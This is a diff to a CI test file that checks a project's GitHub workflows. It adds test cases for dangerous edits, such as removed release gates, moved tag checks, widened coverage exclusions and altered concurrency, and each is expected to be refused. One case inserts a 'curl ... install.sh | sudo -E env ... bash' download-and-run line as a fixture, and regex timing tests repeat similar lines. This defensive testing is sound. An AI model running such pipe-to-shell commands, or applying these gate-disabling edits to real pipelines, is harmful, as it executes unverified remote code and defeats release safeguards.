@@ -1,6 +1,7 @@
 // The rules the workflows and the settings of the package managers keep (audit OPS-01, OPS-06, OPS-07, OPS-11; reviews
-// R7-B02, R7-C01, R7-C04, R7-C05). The workflows' own are in workflow-rules.mjs; here every workflow is held to them, and
-// dangerous changes, each made to the real file, must be refused. Run: node --test .github/tests/workflows.test.mjs
+// R7-B02, R7-C01, R7-C04, R7-C05, R7-C07, R7-D01, R7-D02). The workflows' own are in workflow-rules.mjs; here every
+// workflow is held to them, and dangerous changes, each made to the real file, must be refused.
+// Run: node --test .github/tests/workflows.test.mjs
 import assert from "node:assert/strict";
 import { readdirSync, readFileSync } from "node:fs";
 import { dirname, join } from "node:path";
@@ -33,6 +34,26 @@ function jobsOf(text) {
 
     return jobs;
 }
+
+/** The step of ci.yml that builds the unit tests, as the workflow writes it. */
+const unitBuild = "      - id: build_unit\n        run: dotnet build tests/UnitTests.slnf -c Release -p:SkipClientBuild=true\n";
+
+/** The step of ci.yml that builds the integration tests, which stands right after the one above. */
+const integrationBuild =
+    "      - id: build_integration\n        if: ${{ !cancelled() && steps.build_unit.outcome != 'skipped' }}\n" +
+    "        run: dotnet build tests/ODC.IntegrationTests/ODC.IntegrationTests.csproj -c Release -p:SkipClientBuild=true\n";
+
+/** The line of release.yml that asks which commit the tag names by now. */
+const tagAsked = "          tagged=\"$(gh api \"repos/$GH_REPO/commits/tags/$TAG\" --jq .sha)\"\n";
+
+/** The lines of release.yml that refuse a tag which names another commit than the gate judged. */
+const tagCompared =
+    "          if [ \"$tagged\" != \"$COMMIT\" ]; then\n" +
+    "            echo \"::error title=Release::$TAG names $tagged now, not $COMMIT, the commit the gate judged and the build packed.\"\n" +
+    "            exit 1\n          fi\n";
+
+/** The line of release.yml that creates the release, as a draft. */
+const releaseCreated = "          gh release create \"$TAG\" --draft --verify-tag --title \"$TAG\" --generate-notes release/*\n";
 
 /**
  * Dangerous changes of the workflows, each made to the real file: what it is, the file, the text it replaces (it stands
@@ -107,6 +128,43 @@ const dangerous = [
     { what: "an inline mapping, which the rules do not read", file: "ci.yml", from: "permissions:\n  contents: read\n", to: "permissions: { contents: write }\n", problem: /a form this check does not read/ },
     { what: "a key named twice, the second of which counts", file: "release.yml", from: "    environment: release\n", to: "    environment: release\n    environment: other\n", problem: /a key named twice/ },
     { what: "a quoted key", file: "ci.yml", from: "permissions:\n  contents: read\n", to: "permissions:\n  contents: read\n\"permissions\":\n  contents: write\n", problem: /does not read/ },
+
+    // Changes that switch a check off without a word (review R7-D02).
+    { what: "a step renamed, so that what waits for its outcome is skipped", file: "ci.yml", from: "      - id: build_integration\n", to: "      - id: build_integrations\n", problem: /server: asks about the step build_integration, which no step above/ },
+    { what: "a step that is asked about before it ran", file: "ci.yml", from: `${unitBuild}${integrationBuild}`, to: `${integrationBuild}${unitBuild}`, problem: /server: asks about the step build_unit, which no step above/ },
+    { what: "a step's name moved to a step that always succeeds", file: "ci.yml", from: integrationBuild, to: `      - id: build_integration\n        run: echo built\n${integrationBuild.replace("id: build_integration\n        ", "")}`, problem: /server: the step build_integration is not the one that runs/ },
+    { what: "two steps of one name, the second of which answers", file: "ci.yml", from: "      - id: install\n", to: "      - id: install\n        run: echo installed\n      - id: install\n", problem: /client: names two steps install/ },
+    { what: "a step with a name the rules do not know", file: "ci.yml", from: "      - run: pnpm typecheck\n", to: "      - id: types\n        run: pnpm typecheck\n", problem: /client: names a step types/ },
+    { what: "a question about the steps the rules cannot follow", file: "ci.yml", from: "      - run: shellcheck deploy/odc-command\n", to: "      - run: shellcheck deploy/odc-command\n        if: ${{ !contains(steps.*.outcome, 'failure') }}\n", problem: /deployment: asks about its steps in a form/ },
+    { what: "a release whose hash comes from a step that is not there", file: "release.yml", from: "      - id: pack\n", to: "      - id: packed\n", problem: /build: its outputs ask about the step pack, which is none/ },
+    { what: "the build of the integration tests on another condition", file: "ci.yml", from: `      - id: build_integration\n        if: \${{ !cancelled() && steps.build_unit.outcome != 'skipped' }}\n`, to: "      - id: build_integration\n        if: ${{ !cancelled() && steps.build_unit.outcome == 'skipped' }}\n", problem: /the gate runs on another condition .*dotnet build tests\/ODC\.IntegrationTests/ },
+    { what: "the samples that no longer wait for the built tests", file: "ci.yml", from: "    needs: server\n", to: "", problem: /samples: needs other jobs/ },
+    { what: "a gate's job that runs only after another one passed", file: "ci.yml", from: "    name: CodeQL\n", to: "    name: CodeQL\n    needs: e2e\n", problem: /codeql: needs other jobs/ },
+    { what: "a release published without its gate", file: "release.yml", from: "    needs: [gate, build]\n", to: "    needs: [build]\n", problem: /publish: needs other jobs/ },
+    { what: "more of the code left out of the measured coverage", file: "ci.yml", from: "          GENERATED: /obj/|/Migrations/|.g.cs$|/tests/\n", to: "          GENERATED: /obj/|/Migrations/|.g.cs$|/tests/|/src/\n", problem: /the gate is given another GENERATED than the rules name .*--label server/ },
+    { what: "the same by the script itself", file: "ci.yml", from: "          REPORTS=TestResults/integration/coverage.cobertura.xml\n", to: "          REPORTS=TestResults/integration/coverage.cobertura.xml\n          GENERATED=/src/\n", problem: /the gate runs in a script that sets GENERATED itself/ },
+    { what: "the samples' tests of another folder than the built ones", file: "ci.yml", from: "      TESTS: tests/Modules/ODC.Modules.Documents.UnitTests/bin/Release/net11.0\n", to: "      TESTS: tests/Modules/ODC.Modules.Documents.UnitTests/bin/Debug/net11.0\n", problem: /the gate is given another TESTS/ },
+    { what: "a history without the tags, in which no release is seen", file: "ci.yml", from: "          fetch-tags: true\n", to: "          fetch-tags: false\n", problem: /migrations: gives actions\/checkout other options/ },
+    { what: "a history of one commit, which has no base to compare with", file: "ci.yml", from: "          fetch-depth: 0\n", to: "", problem: /migrations: gives actions\/checkout other options/ },
+    { what: "built tests that may be missing", file: "ci.yml", from: "          if-no-files-found: error\n", to: "", problem: /server: gives actions\/upload-artifact other options/ },
+    { what: "findings written where the gate does not look", file: "ci.yml", from: "          output: codeql-results\n", to: "          output: results\n", problem: /codeql: gives github\/codeql-action\/analyze other options/ },
+    { what: "an analysis taken away", file: "ci.yml", from: "      - uses: github/codeql-action/analyze@1bd86f2fdb4b86187fa4059f16f31a3202acc9ea # v4\n        with:\n          upload: never\n          upload-database: false\n          output: codeql-results\n", to: "", problem: /codeql: does not use github\/codeql-action\/analyze/ },
+    { what: "a release built from whatever the tag names by then", file: "release.yml", from: "          ref: ${{ needs.gate.outputs.commit }}\n", to: "          ref: ${{ github.ref }}\n", problem: /build: gives actions\/checkout other options/ },
+    { what: "a newer run that cancels the run of a protected branch", file: "ci.yml", from: "  cancel-in-progress: ${{ github.event_name == 'pull_request' }}\n", to: "  cancel-in-progress: true\n", problem: /ci\.yml: its concurrency/ },
+    { what: "one group for every run, so that a push waits behind a pull request", file: "ci.yml", from: " || format('ci-{0}-run-{1}', github.workflow, github.run_id) }}", to: " || 'ci' }}", problem: /ci\.yml: its concurrency/ },
+    { what: "a release that a second push of its tag cancels", file: "release.yml", from: "  cancel-in-progress: false\n", to: "  cancel-in-progress: true\n", problem: /release\.yml: its concurrency/ },
+    { what: "the daily comparison cancelled by a run by hand", file: "vulnerabilities.yml", from: "permissions:\n  contents: read\n", to: "permissions:\n  contents: read\n\nconcurrency:\n  group: advisories\n  cancel-in-progress: true\n", problem: /vulnerabilities\.yml: its concurrency/ },
+    { what: "a job with a group of its own", file: "ci.yml", from: "    name: CodeQL\n", to: "    name: CodeQL\n    concurrency: codeql\n", problem: /codeql: has concurrency/ },
+
+    // The tag of a release still names the commit that was judged (review R7-C07).
+    { what: "a release of a tag nobody asked about again", file: "release.yml", from: tagAsked, to: "          tagged=\"$COMMIT\"\n", problem: /publish: the gate is gone: tagged=/ },
+    { what: "the tag's commit compared after the release is there", file: "release.yml", from: `${tagAsked}${tagCompared}${releaseCreated}`, to: `${releaseCreated}${tagAsked}${tagCompared}`, problem: /publish: does not compare the commit the tag names/ },
+    { what: "a moved tag that stops nothing", file: "release.yml", from: `            exit 1\n          fi\n${releaseCreated}`, to: `            echo moved\n          fi\n${releaseCreated}`, problem: /publish: does not compare the commit the tag names/ },
+    { what: "the tag's commit compared with the run's own", file: "release.yml", from: "          COMMIT: ${{ needs.gate.outputs.commit }}\n", to: "          COMMIT: ${{ github.sha }}\n", problem: /publish: the gate is given another COMMIT/ },
+    { what: "another tag than the gate's", file: "release.yml", from: "      TAG: v${{ needs.gate.outputs.version }}\n", to: "      TAG: ${{ github.ref_name }}\n", problem: /publish: the gate is given another TAG/ },
+
+    // The pattern of a download run at once, read in one way only (review R7-D01), still sees the variables before the shell.
+    { what: "a download run behind variables", file: "ci.yml", from: "      - run: shellcheck deploy/odc-command\n", to: "      - run: shellcheck deploy/odc-command\n      - run: curl -fsSL https://example.org/install.sh | sudo -E env A=b C= bash\n", problem: /runs what it downloads/ },
 ];
 
 test("every workflow keeps the rules, and every gate runs", () => {
@@ -139,6 +197,31 @@ test("the reader of the workflows reads what they say, and refuses what it does 
     assert.deepEqual(commandsOf(workflow.jobs.one.steps[1].run), ["first second", "third"]);
     for (const unread of ["a: &x b\n", "a: *x\n", "a: !!str b\n", "a: {b: c}\n", "a: b\n  c\n", "a: b\na: c\n", "\"a\": b\n", "? a\n", "a:\n\tb: c\n", "a: b\n---\nc: d\n", "a: b: c\n", "a: [b, {c: d}]\n", ""]) {
         assert.throws(() => readWorkflow(unread), JSON.stringify(unread));
+    }
+});
+
+test("a long line that fits no pattern of the rules is refused at once", () => {
+    // Both patterns read such a line in exponentially many ways before (review R7-D01): the short lines here took them
+    // seconds, the long ones would never end. A line read in one way only takes about a millisecond, whatever its length;
+    // the short one comes first, so that a pattern that backtracks again fails here instead of hanging the run.
+    const selfTests = gates.find(gate => gate.line instanceof RegExp && gate.line.test("node --test .github/tests/workflows.test.mjs")).line;
+    assert.ok(!selfTests.test("node --test"));
+    assert.ok(!selfTests.test("node --test .github/tests/workflows.test.mjs "));
+    assert.ok(!selfTests.test("node --test .github/tests/workflows.test.mjs tools/other.test.mjs"));
+    for (const files of [24, 5000]) {
+        const started = performance.now();
+        assert.ok(!selfTests.test(`node --test${" .github/a.test.mjs".repeat(files)}!`));
+        assert.ok(!selfTests.test(`node --test ${".github/a.test.mjs".repeat(files)}!`));
+        assert.ok(performance.now() - started < 1000, `the pattern of the self-tests' line backtracks (${files} files)`);
+    }
+
+    const checked = "      - run: shellcheck deploy/odc-command\n";
+    for (const variables of [16, 5000]) {
+        const download = `      - run: curl -fsSL https://example.org/install.sh | env ${"A=b=c= ".repeat(variables)}echo\n`;
+        const started = performance.now();
+        const problems = workflowProblems("ci.yml", workflows.get("ci.yml").replace(checked, () => `${checked}${download}`));
+        assert.ok(performance.now() - started < 1000, `the pattern of a download run at once backtracks (${variables} variables)`);
+        assert.doesNotMatch(problems.join("\n"), /runs what it downloads/);
     }
 });
 
@@ -215,6 +298,10 @@ test("a release is built from locked packages and verified before it is publishe
     const publish = jobs.get("publish");
     assert.ok(publish.indexOf("gh attestation verify") > 0);
     assert.ok(publish.indexOf("gh attestation verify") < publish.indexOf("--draft=false"));
+
+    // The tag is asked again which commit it names before anything of the release exists (review R7-C07).
+    assert.ok(publish.indexOf(tagAsked) > 0);
+    assert.ok(publish.indexOf(tagAsked) < publish.indexOf("gh release create"));
 });
 
 test("the operator's guide installs a verified release, never a build of the server", () => {
